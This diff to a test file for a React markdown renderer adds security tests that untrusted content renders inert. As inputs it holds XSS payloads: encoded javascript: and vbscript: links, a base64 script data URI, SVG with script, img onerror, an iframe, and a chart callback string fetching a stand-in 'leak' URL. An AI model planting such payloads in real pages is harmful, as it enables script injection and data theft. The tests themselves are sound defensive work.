@@ -14,6 +14,7 @@ import assert from 'node:assert/strict';
 import { test } from 'node:test';
 import { renderToStaticMarkup } from 'react-dom/server';
 
+import { stripFunctionStrings } from './ChartRenderer';
 import { MarkdownRenderer } from './MarkdownRenderer';
 
 const README_URL = '/pipelines/acme.docBrain/v3/README.md';
@@ -131,10 +132,101 @@ test('untrusted: raw HTML shows as text', () => {
 	assert.match(html, /&lt;b&gt;bold&lt;\/b&gt;/);
 });
 
-test('untrusted: a chartjs block shows as code', () => {
+test('untrusted: a chartjs block still draws, on a canvas', () => {
 	const html = renderToStaticMarkup(<MarkdownRenderer untrusted content={CHART} />);
-	assert.doesNotMatch(html, /<canvas\b/i);
-	assert.match(html, /datasets/);
+	assert.match(html, /<canvas\b/i);
+	assert.doesNotMatch(html, FETCHING_ATTR);
+});
+
+test('untrusted: a chart config holding an image URL or a function string fetches nothing', () => {
+	// A URL where Chart.js takes a point style, a CSS url() in a color, and a function string in a callback
+	const hostile = {
+		type: 'line',
+		data: { labels: ['a'], datasets: [{ label: 'n', data: [1], pointStyle: 'http://example.test/p.png', backgroundColor: 'url(http://example.test/bg.png)' }] },
+		options: { plugins: { tooltip: { callbacks: { label: "function () { fetch('http://example.test/leak') }" } } } },
+	};
+	const html = renderToStaticMarkup(<MarkdownRenderer untrusted content={['```chartjs', JSON.stringify(hostile), '```'].join('\n')} />);
+	assert.match(html, /<canvas\b/i);
+	assert.doesNotMatch(html, FETCHING_ATTR);
+	assert.doesNotMatch(html, /example\.test/);
+
+	// The config the chart is drawn from is plain data: the function string is gone, and a string
+	// is never loaded as an image (Chart.js draws an image point style only from an image object)
+	const drawn = stripFunctionStrings(hostile) as typeof hostile;
+	assert.equal(drawn.options.plugins.tooltip.callbacks.label, undefined);
+	assert.equal(typeof drawn.data.datasets[0].pointStyle, 'string');
+});
+
+test('untrusted: no scriptable or unknown link scheme survives, however it is spelled', () => {
+	const content = [
+		'[a](javascript:alert(1))',
+		'[b](JaVaScRiPt:alert(1))',
+		'[c](&#x6A;avascript:alert(1))',
+		'[d](javascript&colon;alert(1))',
+		'<javascript:alert(1)>',
+		'[e][ref]',
+		'[f](vbscript:msgbox(1))',
+		'[g](data:text/html;base64,PHNjcmlwdD5hbGVydCgxKTwvc2NyaXB0Pg==)',
+		'[h](tel:+15551234)',
+		'',
+		'[ref]: javascript:alert(1)',
+	].join('\n\n');
+	const html = renderToStaticMarkup(<MarkdownRenderer untrusted content={content} />);
+	assert.doesNotMatch(html, /href="[^"]*(?:script|data|tel):/i);
+	// Each keeps its words
+	for (const text of ['>a<', '>b<', '>c<', '>d<', '>e<', '>f<', '>g<', '>h<']) assert.ok(html.includes(text), `missing ${text}`);
+});
+
+test('untrusted: data: and SVG images, inline SVG and its script make no element', () => {
+	const content = [
+		'![png](data:image/png;base64,QUJD)',
+		'![svg](data:image/svg+xml;base64,PHN2ZyB4bWxucz0iaHR0cDovL3d3dy53My5vcmcvMjAwMC9zdmciPjxzY3JpcHQ+YWxlcnQoMSk8L3NjcmlwdD48L3N2Zz4=)',
+		'<img src="data:image/svg+xml,%3Csvg%3E%3C/svg%3E" alt="raw">',
+		'<svg><script>alert(1)</script><image href="http://example.test/x.png"/></svg>',
+	].join('\n\n');
+	const html = renderToStaticMarkup(<MarkdownRenderer untrusted content={content} />);
+	assert.doesNotMatch(html, /<(?:img|svg|image|script)\b/i);
+	assert.doesNotMatch(html, FETCHING_ATTR);
+	assert.match(html, />png</);
+	assert.match(html, />svg</);
+});
+
+test('untrusted: an HTML comment shows as text and hides nothing', () => {
+	const html = renderToStaticMarkup(<MarkdownRenderer untrusted content={'before <!-- <img src="http://example.test/x.png" onerror="alert(1)"> --> after'} />);
+	assert.doesNotMatch(html, /<img\b/i);
+	assert.doesNotMatch(html, /<!--/);
+	assert.match(html, /&lt;!--/);
+});
+
+test('untrusted: a multi-line HTML block shows as text, every element in it inert', () => {
+	const content = ['<div onclick="alert(1)">', '<script>alert(1)</script>', '<img src="http://example.test/x.png">', '<iframe src="http://example.test/"></iframe>', '</div>'].join('\n');
+	const html = renderToStaticMarkup(<MarkdownRenderer untrusted content={content} />);
+	assert.doesNotMatch(html, /<(?:div onclick|script|img|iframe)\b/i);
+	assert.doesNotMatch(html, FETCHING_ATTR);
+	assert.match(html, /&lt;script&gt;/);
+});
+
+test('inheritText: a note keeps its own color: no inline color on the wrapper or its paragraphs', () => {
+	const html = renderToStaticMarkup(
+		<div style={{ color: 'rgb(1, 2, 3)', fontSize: '0.75rem' }}>
+			<MarkdownRenderer untrusted inheritText content={'first\n\nsecond with `code`'} />
+		</div>,
+	);
+	// The renderer's own wrapper (the second div) sets no style, and no paragraph or code sets a color or a size
+	assert.match(html, /^<div style="color:rgb\(1, 2, 3\);font-size:0.75rem"><div>/);
+	assert.doesNotMatch(html, /<(?:p|code) style="[^"]*(?:color|font-size)/);
+});
+
+test('inheritText: a code block keeps its typeface but takes the note size', () => {
+	const html = renderToStaticMarkup(<MarkdownRenderer untrusted inheritText content={'```js\nconst a = 1;\n```'} />);
+	assert.match(html, /font-size:inherit/);
+	assert.doesNotMatch(html, /font-size:12px/);
+});
+
+test('default: the wrapper and paragraphs set their own color and size, as before', () => {
+	const html = renderToStaticMarkup(<MarkdownRenderer content="text" />);
+	assert.match(html, /^<div style="font-size:13px;line-height:1.6;color:var\(--rr-text-primary\)/);
+	assert.match(html, /<p style="margin:4px 0;color:var\(--rr-text-primary\)">/);
 });
 
 test('untrusted: an html block shows as code, not a live frame', () => {
